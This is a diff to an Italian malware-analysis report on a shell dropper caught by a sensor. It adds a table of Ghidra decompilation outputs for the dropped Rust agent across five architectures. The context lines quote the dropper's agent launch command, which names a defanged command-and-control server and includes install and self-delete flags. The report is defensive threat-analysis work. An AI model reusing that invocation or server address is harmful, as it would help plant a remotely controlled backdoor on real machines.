@@ -44,3 +44,22 @@ Cosa fa lo script (305 righe, `sh` POSIX):
 - avvia l'agente con `--server 94.183.208[.]26:9000,94.183.208[.]26:443 --key <chiave> --ssh-pub "" --install --self-delete` (con `setsid`, `nohup` o direttamente). La chiave di 64 caratteri esadecimali non è riportata.
 
 L'agente non è stato catturato: il sensore ha ricevuto solo lo script. Non è stato contattato il server.
+
+## Decompilazione
+
+Ghidra 11.4.3 (headless, script `script/DecompileFiltered.java`), poi `clean_c.py`: tolti i commenti WARNING di Ghidra e, dove indicato, le funzioni di libreria.
+
+| File in `decompiled/` | Dimensione | Cosa contiene |
+|---|---:|---|
+| `r2_agent_arm64.c.xz` | 777 KB | esportazione completa Ghidra |
+| `r2_agent_arm64.indice_funzioni.tsv` | 154 KB | indirizzo, righe, nome |
+| `r2_agent_armv6.c.xz` | 674 KB | esportazione completa Ghidra |
+| `r2_agent_armv6.indice_funzioni.tsv` | 73 KB | indirizzo, righe, nome |
+| `r2_agent_armv7.c.xz` | 682 KB | esportazione completa Ghidra |
+| `r2_agent_armv7.indice_funzioni.tsv` | 73 KB | indirizzo, righe, nome |
+| `r2_agent_x64.c.xz` | 873 KB | esportazione completa Ghidra |
+| `r2_agent_x64.indice_funzioni.tsv` | 88 KB | indirizzo, righe, nome |
+| `r2_agent_x86.c.xz` | 761 KB | esportazione completa Ghidra |
+| `r2_agent_x86.indice_funzioni.tsv` | 86 KB | indirizzo, righe, nome |
+
+Agente Rust statico strippato: Ghidra non recupera i nomi, quindi l'esportazione completa (compressa `.c.xz`) include anche la libreria standard di Rust. L'indice elenca indirizzo, righe e nome di ogni funzione.
